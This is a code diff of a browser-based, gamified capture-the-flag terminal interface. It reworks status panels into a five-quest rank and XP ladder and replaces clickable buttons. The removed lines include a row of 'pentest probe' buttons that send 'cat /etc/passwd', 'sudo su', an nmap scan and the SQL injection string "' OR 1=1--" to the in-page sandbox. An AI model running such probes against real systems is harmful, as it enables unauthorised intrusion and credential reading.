+          ctfTty1Body,
+          `${done ? '[✓]' : (cur ? '[►]' : '[#]')} ${q.id} (${q.artifact}) -> R${q.rankNum} +${q.xp}XP`,
+          done ? 'ok' : (cur ? 'warn' : 'dim'),
+          cur
+        );
+      });
+      syncCtfMultiHudSeals();
     }
 
     function pushCtfRadarEvent(rawCmd, outcome) {
@@ -10392,30 +10837,32 @@
         ctfHudTimers.push(tid);
       });
 
-      // TTY1: CTF Mechanics & 3-Layer Rules
-      streamMiniTerm(ctfTty1Body, [
-        ['fs-os@tty1:~$ cat /etc/labyrinth/mechanics.conf', 'cmd'],
-        ['> [RULE 01] Breach 3 CONSECUTIVE sealed layers (18 random tasks).', 'ok'],
-        ['> [LAYER 1] Crypto: Hex->B64, Caesar+Rev, XOR 0x2A, JWT, Atbash, Bin.', 'sys'],
-        ['> [LAYER 2] Net/Web: CIDR, SSRF, TCP Xmas, CORS, DNS SPF, Blind SQLi.', 'sys'],
-        ['> [LAYER 3] Kernel/DFIR: SUID, ELF/ZIP Magic, Cron C2, MD5, Rules.', 'sys'],
-        ['> [LIMIT]   Max 1 cryptic nudge ("hint") per layer. Zero shortcuts.', 'warn']
-      ], 140, 95);
+      // TTY1: Live 5-Quest CTF Ladder & Rank Elevation Mechanics
+      const tty1Lines = [
+        [`fs-os@tty1:~$ quests --ladder (${ctfQuestState.xp} XP)`, 'cmd'],
+        ...CTF_QUEST_CHAIN.map((q) => {
+          const done = ctfQuestState.solvedQuests.includes(q.id);
+          const cur = !done && getActiveQuest()?.id === q.id;
+          return [`${done ? '[✓]' : (cur ? '[►]' : '[#]')} ${q.id} (${q.artifact}) -> R${q.rankNum} +${q.xp}XP`, done ? 'ok' : (cur ? 'warn' : 'dim')];
+        }),
+        ['> Clear OP-01..OP-03 -> Unlock Sector Mirage, climb to Rank 5!', 'sys']
+      ];
+      streamMiniTerm(ctfTty1Body, tty1Lines, 140, 90);
 
-      // TTY2: Interactive Playbook + Clickable Directives
+      // TTY2: Interactive 14-Tool CTF Playbook + Clickable Directives
       streamMiniTerm(ctfTty2Body, [
-        ['fs-os@tty2:~$ man terminaldeck-ctf --quick', 'cmd'],
-        ['  challenge      -> Draw active randomized Layer task', 'ok'],
-        ['  verify <ans>   -> Submit decrypted flag / forensic answer', 'ok'],
-        ['  hint           -> Request 1 cryptic riddle nudge', 'warn'],
-        ['  challenge next -> Swap to another random module', 'sys']
+        ['fs-os@tty2:~$ tools --quick', 'cmd'],
+        ['  quests | challenge | flag <ans> | rank', 'ok'],
+        ['  b64dec | hex2txt | xor | rot13 | caesar', 'sys'],
+        ['  jwtdec | atbash | bin2txt | cidr | chmod', 'sys'],
+        ['  ls | cat <file> | grep | hash | rev', 'warn']
       ], 290, 90, () => {
         const chipRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
-          ['LAUNCH CTF', 'challenge', true],
-          ['NEXT TASK', 'challenge next', false],
-          ['CRYPTIC HINT', 'hint', false],
-          ['HELP', 'help', false],
-          ['STATUS', 'status', false]
+          ['START QUESTS', 'quests', true],
+          ['LIST TOOLS', 'tools', false],
+          ['RANDOM DRILL', 'challenge', false],
+          ['MY RANK', 'rank', false],
+          ['HINT', 'hint', false]
         ].map(([lbl, cmdStr, isPrimary]) => SEC.el('button', {
           type: 'button',
           className: `cmd-ctf-chip-btn${isPrimary ? ' cmd-ctf-chip-btn--primary' : ''}`,
@@ -10426,21 +10873,21 @@
         ctfTty2Body.scrollTop = ctfTty2Body.scrollHeight;
       });
 
-      // TTY3: Live Continuous Linux IDS & Attack Telemetry Stream
+      // TTY3: Live Continuous In-World Labyrinth Sensor (ZERO internal/backend/admin mentions!)
       streamMiniTerm(ctfTty3Body, [
-        ['fs-os@tty3:~$ tail -f /var/log/fs-shield/labyrinth.ids', 'cmd'],
-        ['[INIT] Zero-Trust PAM gate armed :: SHA-256 constant-time', 'ok'],
-        ['[IDS]  MITRE ATT&CK classifier ONLINE (SQLi/XSS/RCE/LFI)', 'sys'],
-        ['[TRAP] Phantom decoy filesystem mounted on /sealed/sector-09', 'warn'],
-        ['[LIVE] Watching TTY0 keystrokes & attack methods live...', 'crit']
+        ['fs-os@tty3:~$ tail -f /var/log/labyrinth/sensor.log', 'cmd'],
+        ['[INIT] Sandboxed CTF Arena armed :: 5 Quests + 18 Drills', 'ok'],
+        ['[IDS]  Behavioral probe analyzer ACTIVE (Zero-Trust Mode)', 'sys'],
+        ['[SEAL] Ranks 1 -> 5 progressive elevation gates online', 'warn'],
+        ['[LIVE] Monitoring TTY0 commands & quest telemetry...', 'crit']
       ], 430, 95);
 
       const ambientRadarLines = [
-        ['[KERNEL] Verifying AES-256-GCM memory veil .......... [ OK ]', 'dim'],
-        ['[IDS]    Zero SQL backend • CSP script-src self locked', 'ok'],
-        ['[SEALS]  3-Layer CTF Gate armed • Sectors 04-09 sealed', 'sys'],
-        ['[DECOY]  Mirage shadow /etc/passwd ready for LFI probes', 'warn'],
-        ['[WATCH]  Awaiting next challenger directive on TTY0...', 'dim']
+        ['[CRYPTO] Verifying AES-256-GCM sandbox veil ......... [ OK ]', 'dim'],
+        ['[SHIELD] Static client sandbox • CSP script-src self locked', 'ok'],
+        ['[QUESTS] 5 progressive CTF missions armed • 1500 XP pool', 'sys'],
+        ['[MIRAGE] Decoy shadow layer armed against traversal probes', 'warn'],
+        ['[WATCH]  Awaiting next challenger command on TTY0...', 'dim']
       ];
       ctfRadarInterval = setInterval(() => {
         if (!overlay.classList.contains('is-open') || ctfHudStageEl.classList.contains('is-hidden') || document.hidden) return;
@@ -10449,19 +10896,19 @@
         appendMiniLine(ctfTty3Body, msg, cls, true);
       }, 3200);
 
-      // TTY4: Interactive Recon & Hacker Probe Lab (Teasing Clickable Attack Methods!)
+      // TTY4: Interactive Sandbox Evidence Filesystem Lab (Click to inspect & solve quests!)
       streamMiniTerm(ctfTty4Body, [
-        ['fs-os@tty4:~$ ls /opt/pentest-probes/ --dare', 'cmd'],
-        ['> Think you can bypass TTY0 with classic pentest methods?', 'warn'],
-        ['> Test any recon/injection vector below — watch FS-SHIELD react:', 'dim']
+        ['fs-os@tty4:~$ ls -la /labyrinth/evidence/', 'cmd'],
+        ['> Click any virtual evidence file below to inspect clues:', 'ok'],
+        ['> Decode with hex2txt, b64dec, cidr, chmod, jwtdec, xor, atbash!', 'dim']
       ], 570, 95, () => {
         const probeRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
-          ['ls -la', 'ls -la'],
-          ['cat /etc/passwd', 'cat /etc/passwd'],
-          ['whoami', 'whoami'],
-          ['nmap -sV', 'nmap -sV 127.0.0.1'],
-          ['sudo su', 'sudo su'],
-          ["' OR 1=1--", "' OR 1=1--"]
+          ['briefing.txt', 'cat briefing.txt'],
+          ['signal_01.hex', 'cat signal_01.hex'],
+          ['waf_alert.log', 'cat waf_alert.log'],
+          ['crontab.bak', 'cat crontab.bak'],
+          ['auth_jwt.tok', 'cat auth_jwt.tok'],
+          ['apex_shard.enc', 'cat apex_shard.enc']
         ].map(([lbl, cmdStr]) => SEC.el('button', {
           type: 'button',
           className: 'cmd-ctf-chip-btn',
@@ -10472,31 +10919,31 @@
         ctfTty4Body.scrollTop = ctfTty4Body.scrollHeight;
       });
 
-      // TTY5: Live Cycling 18-Module Dossier & Active Seal Readout
+      // TTY5: Live Cycling 18-Drill & Toolkit Usage Dossier
       const dossierFrames = [
         () => {
-          const ch = getActiveCtfChallenge();
+          const activeQ = getActiveQuest();
           return [
-            ['fs-os@tty5:~$ watch -n 4 labyr --status', 'cmd'],
-            [`ACTIVE SEAL : LAYER ${ctfStageIdx + 1}/3 (${ch?.id || 'L1'})`, 'ok'],
-            [`DOMAIN      : ${ch?.topic || 'Cryptanalysis'}`, 'sys'],
-            ['DIFFICULTY  : HARD // CRITICAL THINKER REQUIRED', 'warn'],
-            ['FAILURE RATE: 84% of challengers stall at Layer 1', 'dim']
+            ['fs-os@tty5:~$ watch -n 4 labyr --mission', 'cmd'],
+            [`ACTIVE QUEST: ${activeQ?.id || 'OP-01'} (${activeQ?.artifact || 'signal_01.hex'})`, 'ok'],
+            [`RANK STATUS : ${CTF_RANKS[ctfQuestState.rank] || CTF_RANKS[0]}`, 'sys'],
+            [`TOTAL XP    : ${ctfQuestState.xp} / 1500 XP`, 'warn'],
+            ['COMMAND TIP : Run "quests" or "cat briefing.txt" to start!', 'dim']
           ];
         },
         () => [
-          ['fs-os@tty5:~$ labyr --modules layer-1', 'cmd'],
-          ['[L1-01] Chained Hex -> Base64 Double Unwrap', 'sys'],
-          ['[L1-02] Reversed Caesar +7 Cipher Recovery', 'sys'],
-          ['[L1-03] Single-Byte XOR 0x2A Keystream', 'ok'],
-          ['[L1-04..06] JWT Claim • URL+Atbash • 8-Bit Binary', 'dim']
+          ['fs-os@tty5:~$ labyr --examples crypto', 'cmd'],
+          ['$ hex2txt 55 45 68 42  -> Unwrap hex bytes to ASCII', 'sys'],
+          ['$ b64dec Q1lCRVI=      -> Decode Base64 strings', 'sys'],
+          ['$ xor 0x2A 79 62 6b    -> Decrypt XOR keystream', 'ok'],
+          ['$ jwtdec <token>       -> Inspect JWT JSON payload', 'dim']
         ],
         () => [
-          ['fs-os@tty5:~$ labyr --modules layer-2-3', 'cmd'],
-          ['[L2] CIDR Broadcast • Cloud SSRF • TCP Xmas • CORS', 'sys'],
-          ['[L2] DNS SPF Leak • Blind Time-Based SQLi Oracle', 'sys'],
-          ['[L3] SUID 4755 • ELF/ZIP Magic Bytes • Cron C2', 'ok'],
-          ['[L3] Weak MD5 Digest • Firewall Rule Shadowing', 'warn']
+          ['fs-os@tty5:~$ labyr --examples net-dfir', 'cmd'],
+          ['$ cidr 192.168.40.64/26 -> Compute subnet & broadcast', 'sys'],
+          ['$ chmod 4755            -> Decode SUID/SGID/Sticky bits', 'sys'],
+          ['$ rev <txt> | atbash    -> Chain mirror & reverse ciphers', 'ok'],
+          ['$ hash <text>           -> Generate live SHA-256 digest', 'warn']
         ]
       ];
       streamMiniTerm(ctfTty5Body, dossierFrames[0](), 710, 95);
@@ -10507,15 +10954,15 @@
         dossierFrames[ctfDossierIdx]().forEach(([t, c], i, arr) => appendMiniLine(ctfTty5Body, t, c, i === arr.length - 1));
       }, 4200);
 
-      // TTY6: Classified Mystery Teaser — What Waits Behind the Seal?
+      // TTY6: Classified Mystery Teaser — Pure In-World Elevation Rewards (ZERO admin/backend hints!)
       streamMiniTerm(ctfTty6Body, [
-        ['fs-os@tty6:~$ cat /vault/.sector_preview.redacted', 'cmd'],
-        ['[CLEAR LAYER 3] Unlocks SECTOR MIRAGE (Visitor Mode):', 'ok'],
-        ['  + CyberDeckOS V-Display + Live CyberBrowser v3.5', 'sys'],
+        ['fs-os@tty6:~$ cat /labyrinth/.elevation_rewards', 'cmd'],
+        ['[RANK 3 // OP-03] Unlocks SECTOR MIRAGE:', 'ok'],
+        ['  + CyberDeckOS Virtual Display + Live CyberBrowser v3.5', 'sys'],
         ['  + Cyber Anonymous Identity Switcher & Leak Check', 'sys'],
         ['  + Live Global Public CCTV Matrix & 3D Orbital Earth', 'sys'],
-        ['[LAYER-OMEGA // SECTORS 04-09] [ENCRYPTED / REDACTED]', 'crit'],
-        ['> RIDDLE: When Layer 3 falls... is it the core, or the mirage?', 'warn']
+        ['[RANK 5 // OP-05] Unlocks LABYRINTH MASTER APEX BADGE', 'crit'],
+        ['> RIDDLE: When Sector Mirage opens... can you conquer OP-04 & OP-05?', 'warn']
       ], 850, 95);
     }
 
@@ -10697,7 +11144,7 @@
     }
     if (opts && opts.reason === 'world-gate' && !isWorldViewerAuthorized() && typeof overlay._printNotice === 'function') {
       setTimeout(() => {
-        overlay._printNotice('[FS-SHIELD // CHALLENGE GATE] WORLD & V-DISPLAY access is sealed. Solve the randomized Cybersecurity Professional Challenge below — or crack the hidden operator login protocol.', 'warn');
+        overlay._printNotice('[FS-SHIELD // CTF LABYRINTH] WORLD & V-DISPLAY are sealed behind Rank 3. Type "quests", "ls", or "challenge" to elevate your rank through real cybersecurity skill.', 'warn');
         if (typeof overlay._printChallenge === 'function') overlay._printChallenge();
       }, 480);
     }
